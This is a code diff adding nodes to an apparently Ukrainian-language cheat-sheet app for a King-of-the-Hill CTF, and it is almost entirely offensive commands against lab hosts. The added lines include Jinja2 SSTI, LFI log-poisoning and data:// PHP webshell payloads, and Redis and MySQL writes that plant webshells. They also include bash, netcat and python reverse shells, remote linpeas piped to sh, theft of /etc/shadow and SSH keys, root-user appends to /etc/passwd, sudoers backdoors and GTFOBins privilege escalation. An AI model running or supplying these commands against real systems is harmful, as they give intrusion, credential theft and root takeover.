@@ -201,7 +201,174 @@ entry:{tier:0,cat:'recon',kick:'вершина 0',title:'Старт: тунел�
    {c:'./kothscan.sh -l',n:'що взагалі встановлено'},
   ]},
  ],
- next:['web','creds','pvelin','pvewin']},
+ next:['web','flask','ftp','ssh','smb','db','weird','creds','pvelin','pvewin']},
+
+flask:{tier:1,cat:'svc',kick:'гілка · flask',title:'Flask / Python',tag:':5000·8000',
+ sub:'SSTI · debug · API',
+ desc:'Werkzeug у банері = Flask. Головне: debug-pin, SSTI у шаблонах і JWT. Це найчастіший «самописний» сервіс на KotH.',
+ groups:[
+  {h:'Розвідка',items:[
+   {c:'curl -sI http://10.0.<G>0.10:5000/',n:'Werkzeug? версія?'},
+   {c:'ffuf -s -w /usr/share/wordlists/dirb/common.txt -u http://10.0.<G>0.10:5000/FUZZ -mc 200,301,302,403 -rate 40',n:'директорії'},
+   {c:'for w in api flag admin debug console login user status source app; do echo "$(curl -s -o /dev/null -w %{http_code} http://10.0.<G>0.10:5000/$w)  /$w"; done',n:'без тулз'},
+  ]},
+  {h:'SSTI (Jinja2)',ok:1,items:[
+   {c:'curl -s "http://10.0.<G>0.10:5000/?name={{7*7}}"',n:'49 у відповіді = SSTI є'},
+   {c:'curl -s "http://10.0.<G>0.10:5000/?name={{config}}"',n:'усі секрети й шляхи'},
+   {c:'curl -s --data-urlencode "name={{ cycler.__init__.__globals__.os.popen(\'id\').read() }}" -G http://10.0.<G>0.10:5000/',n:'RCE через Jinja'},
+  ]},
+  {h:'Debug / API',items:[
+   {c:'curl -s "http://10.0.<G>0.10:5000/неіснуючий"',n:'Werkzeug debugger? тоді PIN'},
+   {c:'curl -s http://10.0.<G>0.10:5000/api/ | python3 -m json.tool',n:'перелік ендпоінтів'},
+   {c:'curl -s -X POST http://10.0.<G>0.10:5000/api/login -H "Content-Type: application/json" -d \'{"u":"admin","p":"admin"}\'',n:'дефолтні креденшели'},
+   {c:'echo "<JWT>" | cut -d. -f2 | base64 -d 2>/dev/null',n:'alg:none або слабкий секрет у payload'},
+  ]},
+ ],
+ next:['creds','pvelin']},
+
+ssh:{tier:1,cat:'svc',kick:'гілка · ssh',title:'SSH',tag:':22',
+ sub:'звідки беруться креди',
+ desc:'SSH на KotH — не «вгадати пароль», а знайти ключ або переюз пароля з конфігу. Брутфорс заборонений правилом 3.9.',
+ groups:[
+  {h:'Вхід',items:[
+   {c:'ssh user@10.0.<G>0.10',n:'звичайно'},
+   {c:'ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null user@10.0.<G>0.10',n:'щоб не забивати known_hosts'},
+   {c:'chmod 600 id_rsa && ssh -i id_rsa user@10.0.<G>0.10',n:'ключ (права обов’язково 600)'},
+  ]},
+  {h:'Звідки креди',ok:1,items:[
+   {c:'curl -s "http://10.0.<G>0.10/?page=/etc/passwd" | grep -E "bash|sh$"',n:'LFI → список юзерів'},
+   {c:'curl -s "http://10.0.<G>0.10/?page=/home/bob/.ssh/id_rsa" > id_rsa && chmod 600 id_rsa',n:'LFI → ключ'},
+   {c:'grep -rIn -E "pass(word)?" /var/www 2>/dev/null | head',n:'пароль з конфігу → той самий на SSH'},
+   {c:'ssh-keygen -t ed25519 -N "" -f /tmp/k && echo "свій ключ у authorized_keys після root"',n:'наш зворотний бік'},
+  ]},
+ ],
+ next:['pvelin','foothold']},
+
+smb:{tier:1,cat:'svc',kick:'гілка · smb',title:'SMB / NFS',tag:':445 · :2049',
+ sub:'шари і no_root_squash',
+ desc:'SMB — анонімні шари й креденшели. NFS з no_root_squash = root за 30 секунд, якщо є запис.',
+ groups:[
+  {h:'SMB',items:[
+   {c:'smbclient -L //10.0.<G>0.10/ -N',n:'список шарів без пароля'},
+   {c:'smbclient //10.0.<G>0.10/share -N',n:'зайти в шар'},
+   {c:'smbmap -H 10.0.<G>0.10',n:'права на шари'},
+   {c:'enum4linux -a 10.0.<G>0.10',n:'юзери, групи, політика'},
+   {c:'nmap -p445 --script smb-vuln-ms17-010,smb-vuln-ms08-067 10.0.<G>0.10',n:'старі CVE'},
+  ]},
+  {h:'NFS',items:[
+   {c:'showmount -e 10.0.<G>0.10',n:'що експортовано'},
+   {c:'sudo mount -t nfs 10.0.<G>0.10:/export /mnt',n:'змонтувати'},
+   {c:'cp /bin/bash /mnt/b && chmod +s /mnt/b',n:'no_root_squash → SUID у шарі'},
+   {c:'/mnt/b -p',n:'на цілі'},
+  ]},
+ ],
+ next:['creds','pvelin']},
+
+db:{tier:1,cat:'svc',kick:'гілка · бази',title:'MySQL · Postgres · Redis',tag:':3306·5432·6379',
+ sub:'часто без пароля',
+ desc:'На KotH БД майже завжди з дефолтним доступом. Redis без auth = запис файлу в /var/www = RCE.',
+ groups:[
+  {h:'Підключення',items:[
+   {c:'mysql -h 10.0.<G>0.10 -u root',n:'root без пароля — класика'},
+   {c:'SHOW DATABASES; USE app; SHOW TABLES; SELECT * FROM users;',n:'у сесії'},
+   {c:'psql -h 10.0.<G>0.10 -U postgres',n:'postgres, часто trust-автентифікація'},
+   {c:'redis-cli -h 10.0.<G>0.10 INFO',n:'Redis без auth?'},
+   {c:'mongo 10.0.<G>0.10',n:'Mongo без auth'},
+  ]},
+  {h:'Redis → RCE',ok:1,items:[
+   {c:'redis-cli -h 10.0.<G>0.10 CONFIG SET dir /var/www/html',n:'1. куди писати'},
+   {c:'redis-cli -h 10.0.<G>0.10 CONFIG SET dbfilename sh.php',n:'2. ім’я файлу'},
+   {c:'redis-cli -h 10.0.<G>0.10 SET x "<?php system($_GET[c]); ?>" && redis-cli -h 10.0.<G>0.10 SAVE',n:'3. записати і зберегти'},
+   {c:'curl -s "http://10.0.<G>0.10/sh.php?c=id"',n:'4. RCE'},
+  ]},
+  {h:'MySQL → файл',items:[
+   {c:'SELECT "<?php system($_GET[c]); ?>" INTO OUTFILE "/var/www/html/s.php";',n:'якщо secure_file_priv дозволяє'},
+   {c:'SELECT LOAD_FILE("/etc/passwd");',n:'читання файлів'},
+  ]},
+ ],
+ next:['creds','pvelin']},
+
+weird:{tier:1,cat:'svc',kick:'гілка · інше',title:'Дивні порти',tag:'невідомий банер',
+ sub:'не вгадуй по номеру',
+ desc:'Тип сервісу визначай банером, а не номером порту. SSH на 80 і веб на 22 — нормальна практика оргів.',
+ groups:[
+  {h:'Ідентифікація',items:[
+   {c:'nc -nv 10.0.<G>0.10 <порт>',n:'що відповідає'},
+   {c:'printf "GET / HTTP/1.0\\r\\n\\r\\n" | nc 10.0.<G>0.10 <порт>',n:'сирий HTTP'},
+   {c:'nmap -sV -p <порт> 10.0.<G>0.10',n:'-sV читає банер'},
+   {c:'curl -sI http://10.0.<G>0.10:<порт>/',n:'а якщо це HTTP на дивному порту'},
+  ]},
+  {h:'Що ще спробувати',items:[
+   {c:'curl -H "Host: internal" http://10.0.<G>0.10/',n:'vhost-роутинг'},
+   {c:'curl -k -v https://10.0.<G>0.10/ 2>&1 | grep -i "subject\\|CN"',n:'CN серта підказує хостнейм'},
+   {c:'openssl s_client -connect 10.0.<G>0.10:443 -servername <name> 2>/dev/null | openssl x509 -noout -text',n:'той самий серт детально'},
+  ]},
+ ],
+ next:['creds','pvelin']},
+
+foothold:{tier:2,cat:'foot',kick:'етап 2',title:'Foothold + shell',tag:'стабільний TTY',
+ sub:'listener → reverse → pty',
+ desc:'Нестабільний shell коштує хвилин. Стабілізуй одразу: pty.spawn + stty raw. І постав свій listener заздалегідь.',
+ groups:[
+  {h:'Listener у себе',items:[
+   {c:'rlwrap nc -lvnp 4444',n:'з історією і стрілками'},
+  ]},
+  {h:'Reverse shell на цілі',items:[
+   {c:'bash -i >& /dev/tcp/10.8.<G>.x/4444 0>&1',n:'bash'},
+   {c:'rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.8.<G>.x 4444 > /tmp/f',n:'без bash'},
+   {c:'python3 -c "import socket,os,pty;s=socket.socket();s.connect((\'10.8.<G>.x\',4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\'/bin/sh\')"',n:'python'},
+  ]},
+  {h:'Стабілізувати TTY',ok:1,items:[
+   {c:'python3 -c "import pty; pty.spawn(\'/bin/bash\')"',n:'1. отримати pty'},
+   {c:'Ctrl+Z   потім:   stty raw -echo; fg',n:'2. локально, щоб працювали стрілки'},
+   {c:'export TERM=xterm; stty rows 50 columns 200',n:'3. розмір вікна'},
+  ]},
+  {h:'Передати інструменти',items:[
+   {c:'cd ~/ctf/kothkit && python3 -m http.server 8080',n:'на Kali'},
+   {c:'curl -s http://10.8.<G>.x:8080/kit.tgz | tar -xzf - -C /root/.kc',n:'на цілі: kit одразу'},
+   {c:'curl -s http://10.8.<G>.x:8080/linpeas.sh | sh 2>/dev/null | head -100',n:'linpeas без файлу'},
+  ]},
+ ],
+ next:['pvelin','creds','root','pivot']},
+
+pivot:{tier:2,cat:'foot',kick:'етап 2',title:'Pivot / тунелі',tag:'якщо БД лише локально',
+ sub:'ssh -L · chisel · socat',
+ desc:'Сервіс слухає 127.0.0.1 — значить діра є, але ззовні не видно. Тунель робить її доступною. Для KotH: ssh -L найбезпечніше, chisel якщо ssh немає.',
+ groups:[
+  {h:'Нащо',items:[
+   {c:'ss -tlnp | grep 127.0.0.1',n:'що слухає лише локально'},
+  ]},
+  {h:'ssh -L (найкраще)',ok:1,items:[
+   {c:'ssh -L 9000:127.0.0.1:6379 user@10.0.<G>0.10',n:'локальний порт → сервіс цілі'},
+   {c:'redis-cli -h 127.0.0.1 -p 9000',n:'працюємо як з локальним'},
+  ]},
+  {h:'chisel (лише shell)',items:[
+   {c:'./chisel server -p 8000 --reverse',n:'на Kali'},
+   {c:'./chisel client 10.8.<G>.x:8000 R:9000:127.0.0.1:6379',n:'на цілі'},
+  ]},
+  {h:'socat (грубо)',items:[
+   {c:'socat TCP-LISTEN:9000,fork TCP:127.0.0.1:6379',n:'на цілі'},
+   {c:'⚠ видно ВСІМ командам — на KotH краще ssh -L / chisel',n:''},
+  ]},
+ ],
+ next:['db','pvelin']},
+
+ftp:{tier:1,cat:'svc',kick:'гілка · ftp',title:'FTP',tag:':21',
+ sub:'anonymous?',
+ desc:'Спробуй анонімний вхід — часто там одразу лежать файли з кредами або прапорцями.',
+ groups:[
+  {h:'Вхід',items:[
+   {c:'ftp 10.0.<G>0.10',n:'anonymous / anonymous (або Enter)'},
+   {c:'ls -la ; binary ; mget *',n:'у сесії'},
+   {c:'curl ftp://10.0.<G>0.10/ --user anonymous:anonymous',n:'неінтерактивно'},
+   {c:'wget -r ftp://anonymous:anonymous@10.0.<G>0.10/',n:'вивантажити все'},
+   {c:'nmap -p21 --script ftp-anon,ftp-syst 10.0.<G>0.10',n:'перевірка nmap'},
+  ]},
+  {h:'З кредами',items:[
+   {c:'curl ftp://10.0.<G>0.10/secret.txt --user bob:Passw0rd',n:'якщо знайшли логін/пароль'},
+  ]},
+ ],
+ next:['ssh','creds']},
 
 web:{tier:1,cat:'svc',kick:'гілка · web',title:'HTTP / HTTPS',tag:':80·443',
  sub:'огляд → перебір → LFI/RCE',
@@ -220,10 +387,38 @@ web:{tier:1,cat:'svc',kick:'гілка · web',title:'HTTP / HTTPS',tag:':80·44
   ]},
   {h:'Знайшов .env / .git',ok:1,items:[
    {c:'curl -s http://10.0.<G>0.10/.env',n:'паролі БД, API-ключі'},
+   {c:'curl -s http://10.0.<G>0.10/.git/HEAD',n:'є git → тягни його'},
    {c:'git-dumper http://10.0.<G>0.10/.git/ ./repo && cd repo && git log -p | grep -iE "pass|key|flag"',n:'історія комітів = креди'},
+   {c:'curl -s http://10.0.<G>0.10/backup/backup.zip -o b.zip && unzip -o b.zip',n:'бекап = вихідники'},
+   {c:'curl -s http://10.0.<G>0.10/config.php.bak',n:'.bak/.old/.swp — класика'},
+  ]},
+  {h:'LFI: ?page= ?file= ?include=',items:[
+   {c:'curl -s "http://10.0.<G>0.10/?page=/etc/passwd"',n:'абсолютний шлях'},
+   {c:'curl -s "http://10.0.<G>0.10/?page=../../../../etc/passwd"',n:'traversal'},
+   {c:'curl -s "http://10.0.<G>0.10/?page=....//....//etc/passwd"',n:'обхід фільтра ../'},
+   {c:'curl -s "http://10.0.<G>0.10/?page=php://filter/convert.base64-encode/resource=config.php" | base64 -d',n:'читати PHP-джерело'},
+   {c:'getsrc(){ curl -s "http://10.0.<G>0.10/?page=php://filter/convert.base64-encode/resource=$1" | base64 -d; }; getsrc index.php',n:'функція для повторного читання'},
+  ]},
+  {h:'LFI → RCE',items:[
+   {c:'curl -s -A "<?php system(\\$_GET[\'c\']); ?>" http://10.0.<G>0.10/',n:'1. отруїти access.log через User-Agent'},
+   {c:'curl -s "http://10.0.<G>0.10/?page=/var/log/nginx/access.log&c=id"',n:'2. підключити лог як page'},
+   {c:'curl -s "http://10.0.<G>0.10/?page=php://input" --data "<?php system(chr(105).chr(100)); ?>"',n:'без файлу на диску'},
+   {c:'curl -s "http://10.0.<G>0.10/?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUW2NdKTs/Pg=="',n:'data:// wrapper: base64 від <?php system($_GET[c]); ?>'},
+  ]},
+  {h:'SQLi',items:[
+   {c:'curl -s "http://10.0.<G>0.10/item?id=1\'"',n:'перевірка лапкою: помилка = інжект'},
+   {c:'sqlmap -u "http://10.0.<G>0.10/item?id=1" --batch --dbs --threads 1',n:'список БД'},
+   {c:'sqlmap -u "http://10.0.<G>0.10/item?id=1" --batch -D app -T users --dump --threads 1',n:'таблиця users = паролі'},
+   {c:'sqlmap -u "http://10.0.<G>0.10/item?id=1" --batch --os-shell --threads 1',n:'якщо FILE-привілей є'},
+  ]},
+  {h:'Інші дірки',items:[
+   {c:'; id   |   id   $(id)   `id`   %0aid',n:'command injection у будь-якому параметрі'},
+   {c:'curl -s "http://10.0.<G>0.10/fetch?url=http://127.0.0.1:6379/"',n:'SSRF → внутрішні сервіси'},
+   {c:'printf \'<!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]><x>&e;</x>\' > x.xml',n:'XXE, якщо приймає XML'},
+   {c:'curl -s -F "file=@sh.phtml" http://10.0.<G>0.10/upload.php',n:'upload: .phtml/.php5 якщо .php ріжуть'},
   ]},
  ],
- next:['creds','pvelin']},
+ next:['flask','creds','pvelin']},
 
 creds:{tier:1,cat:'svc',kick:'гілка · креди',title:'Креди з файлів',tag:'30 с – 3 хв',
  sub:'найдешевший root',
@@ -247,25 +442,95 @@ creds:{tier:1,cat:'svc',kick:'гілка · креди',title:'Креди з ф�
  ],
  next:['root','pvelin']},
 
-pvelin:{tier:1,cat:'foot',kick:'гілка · linux',title:'Privesc: Linux',tag:'тріаж 90 с',
- sub:'12 векторів за пріоритетом',
- desc:'Повний розбір — docs/PRIVESC-LINUX.md. Тут — те, що робиш першим. Один вектор = максимум 5 хв, не вийшло → наступний.',
+pvelin:{tier:1,cat:'foot',kick:'гілка · linux',title:'Privesc → root',tag:'15 груп',
+ sub:'enum → шаблон → id',
+ desc:'Цикл: enum → читаєш вивід → бачиш що погано → береш шаблон → підставляєш РЕАЛЬНІ імена з enum → id. Заглушки <unit>, ХЕШ, /path/ — заміни тим, що показав enum. Один вектор = 5 хв максимум.',
  groups:[
-  {h:'Тріаж (90 с)',items:[
-   {c:'id; sudo -n -l 2>&1 | head -40; uname -a; cat /etc/os-release | head -3',n:'хто я, що дозволено, яке ядро'},
-   {c:'getcap -r / 2>/dev/null; find / -xdev -perm -4000 -type f 2>/dev/null',n:'capabilities і SUID'},
-   {c:'ss -tlnp; ps auxf --width 200 | head -40',n:'що слухає, що крутиться'},
-   {c:'ls -la /etc/cron.* /var/spool/cron 2>/dev/null; find / -writable -type d 2>/dev/null | grep -vE "^/(proc|sys|run)"',n:'cron і writable-теки'},
+  {h:'0 · старт: enum',ok:1,items:[
+   {c:'id; sudo -n -l 2>&1 | head -40; uname -a; cat /etc/os-release | head -3',n:'з цього починай завжди'},
+   {c:'find / -xdev -perm -4000 -type f 2>/dev/null; find / -xdev -perm -2000 -type f 2>/dev/null; getcap -r / 2>/dev/null',n:'SUID + SGID + capabilities'},
+   {c:'ss -tlnp; ps auxf --width 200 | head -40',n:'що слухає і що крутиться'},
+   {c:'/root/.kc/kothscan.sh -b host -U root -H 10.0.<G>0.10',n:'або наш бандл: linpeas + suid + cron + креди (з Kali)'},
   ]},
-  {h:'Найшвидші вектори',items:[
-   {c:'sudo -n -l',n:'NOPASSWD на бінарник → GTFOBins → root за 10 с'},
-   {c:'ls -la /opt /usr/local/bin /home/*/',n:'кастомні SUID/скрипти оргів — майже завжди тут'},
-   {c:'cat /etc/passwd | grep -v nologin; ls -la /etc/sudoers.d/',n:'зайві root-акаунти, writable sudoers'},
+  {h:'1 · sudo',items:[
+   {c:'sudo -n -l',n:'шукай NOPASSWD і (ALL)'},
+   {c:'sudo find . -exec /bin/sh -p \\; -quit',n:'GTFOBins: find'},
+   {c:'sudo vim -c ":!/bin/sh"',n:'GTFOBins: vim'},
+   {c:'sudo less /etc/profile   →   !/bin/sh',n:'GTFOBins: less'},
+   {c:'sudo awk "BEGIN{system(\"/bin/sh\")}"',n:'GTFOBins: awk'},
+   {c:'sudo env /bin/sh -p',n:'GTFOBins: env'},
+   {c:'sudo python3 -c "import os;os.setuid(0);os.system(\"/bin/sh\")"',n:'GTFOBins: python'},
+   {c:'sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh',n:'GTFOBins: tar (GNU)'},
+   {c:'sudo -V | head -2',n:'1.8.2–1.9.5p1 = Baron Samedit; 1.8.0–1.9.12p1 = sudoedit'},
+   {c:'sudo -u#-1 id',n:'CVE-2019-14287, sudo < 1.8.28'},
+   {c:'sudo -l | grep env_keep',n:'env_keep+=LD_PRELOAD → далі група 9'},
   ]},
-  {h:'CVE (остання черга)',items:[
-   {c:'./PwnKit',n:'polkit 0.105–0.120 — перший серед CVE'},
-   {c:'./dirtypipe /etc/passwd 1',n:'ядро 5.8–5.16.11'},
-   {c:'sudo -V | head -2',n:'sudo 1.8.2–1.9.5p1 = Baron Samedit'},
+  {h:'2 · SUID / SGID',items:[
+   {c:'find / -xdev -perm -4000 -type f 2>/dev/null | grep -vE "^/(bin|usr/bin|usr/sbin|sbin)/"',n:'кастомні бінарники оргів = головне'},
+   {c:'strings ./suid_bin | grep -iE "system|exec|/bin|popen"',n:'що всередині'},
+   {c:'ldd ./suid_bin; readelf -d ./suid_bin | grep -iE "rpath|runpath"',n:'чи можна підмінити .so'},
+   {c:'./suid_bin -p',n:'якщо це обгортка над bash'},
+  ]},
+  {h:'3 · SUID-читання → ключ root',items:[
+   {c:'./suid_cat /root/.ssh/id_rsa > /tmp/id_rsa',n:'read-хелпер'},
+   {c:'./suid_cat /etc/shadow',n:'або хеші → john'},
+   {c:'chmod 600 /tmp/id_rsa && ssh -i /tmp/id_rsa root@127.0.0.1',n:'ключ = root'},
+  ]},
+  {h:'4 · capabilities',items:[
+   {c:'getcap -r / 2>/dev/null',n:'cap_setuid / cap_dac_read_search / cap_sys_admin'},
+   {c:'./python3 -c "import os;os.setuid(0);os.system(\'/bin/bash\')"',n:'cap_setuid на інтерпретаторі'},
+   {c:'./tar cf /root/x /root/flag 2>/dev/null',n:'cap_dac_read_search = читати будь-що'},
+  ]},
+  {h:'5 · cron / timers',items:[
+   {c:'cat /etc/crontab; ls -la /etc/cron.d /etc/cron.* /var/spool/cron 2>/dev/null',n:'що запускається від root'},
+   {c:'find /etc/cron* /opt /usr/local -writable -type f 2>/dev/null',n:'writable-скрипт = root за хвилину'},
+   {c:'echo "bash -i >& /dev/tcp/10.8.<G>.x/4444 0>&1" >> /path/writable.sh',n:'або просто дописати собі key'},
+   {c:'pspy64',n:'показує команди root у реальному часі'},
+  ]},
+  {h:'6 · systemd / сервіси',items:[
+   {c:'systemctl list-timers --all; ls -la /etc/systemd/system/',n:'timers і юніти'},
+   {c:'systemctl cat <unit> | grep ExecStart',n:'чи writable бінарник у ExecStart'},
+   {c:'printf "[Service]\\nExecStartPre=/bin/chmod 4755 /bin/bash\\n" > /etc/systemd/system/<unit>.d/x.conf && systemctl daemon-reload',n:'drop-in, якщо є запис у каталог'},
+  ]},
+  {h:'7 · writable sensitive',items:[
+   {c:'ls -la /etc/passwd /etc/shadow /etc/sudoers /etc/sudoers.d 2>/dev/null',n:'що з них writable'},
+   {c:'openssl passwd -1 -salt x mohyla',n:'згенерувати хеш'},
+   {c:'echo "bk:<hash>:0:0:root:/root:/bin/bash" >> /etc/passwd && su bk',n:'append у passwd'},
+   {c:'echo "www-data ALL=(ALL) NOPASSWD:ALL" >> /etc/sudoers.d/x',n:'writable sudoers.d'},
+  ]},
+  {h:'8 · PATH hijack',items:[
+   {c:'strings ./suid_bin | grep -E "^[a-z]{3,}$"',n:'які команди кличе без шляху'},
+   {c:'printf "#!/bin/sh\\n/bin/bash -p\\n" > /tmp/service && chmod +x /tmp/service',n:'підкладка'},
+   {c:'PATH=/tmp:$PATH ./suid_bin',n:'secure-exec чистить LD_*, але не PATH'},
+  ]},
+  {h:'9 · LD_PRELOAD / зла .so',items:[
+   {c:'gcc -fPIC -shared -o /tmp/x.so x.c -nostartfiles',n:'x.c: __attribute__((constructor)) setuid(0);system("/bin/sh")'},
+   {c:'sudo LD_PRELOAD=/tmp/x.so /usr/bin/<дозволений>',n:'працює, якщо sudoers має env_keep+=LD_PRELOAD'},
+  ]},
+  {h:'10 · групи (дивись id)',items:[
+   {c:'docker run -v /:/mnt --rm -it alpine chroot /mnt sh',n:'група docker = root'},
+   {c:'lxc init ubuntu:20.04 c -c security.privileged=true',n:'група lxc'},
+   {c:'debugfs /dev/sda1 -R "cat /root/flag"',n:'група disk'},
+  ]},
+  {h:'11 · NFS',items:[
+   {c:'showmount -e 10.0.<G>0.10',n:'з нашої Kali'},
+   {c:'sudo mount -t nfs 10.0.<G>0.10:/share /mnt && cp /bin/bash /mnt/b && chmod +s /mnt/b',n:'no_root_squash'},
+   {c:'/share/b -p',n:'на цілі'},
+  ]},
+  {h:'12 · ядро (останнє)',items:[
+   {c:'ls -la /usr/bin/pkexec 2>/dev/null; dpkg -l policykit-1 2>/dev/null | tail -1',n:'polkit 0.105–0.120 = PwnKit, перший серед CVE'},
+   {c:'uname -r',n:'5.8–5.16.11 = DirtyPipe; <4.8.3 = DirtyCow; 5.14–6.6 = nf_tables'},
+  ]},
+  {h:'13 · креди всюди',items:[
+   {c:'grep -rIn -E "pass(word)?[[:space:]]*[=:]" /var/www /opt /srv /home 2>/dev/null | head -20',n:'конфіги'},
+   {c:'cat /home/*/.bash_history ~/.bash_history 2>/dev/null | grep -iE "pass|-p |mysql|ssh"',n:'історія'},
+   {c:'find / -name id_rsa -o -name id_ed25519 2>/dev/null | head',n:'ключі'},
+   {c:'tr "\\0" "\\n" < /proc/<pid>/environ | grep -iE "pass|token"',n:'env root-процесу (потрібен ptrace)'},
+  ]},
+  {h:'14 · версія ПЗ → searchsploit',items:[
+   {c:'dpkg -l | grep -iE "<прога>"; sudo -V; screen --version',n:'що за версія'},
+   {c:'searchsploit screen 4.5.0',n:'шукати PoC'},
+   {c:'searchsploit -m 41154',n:'скопіювати собі'},
   ]},
  ],
  next:['root']},
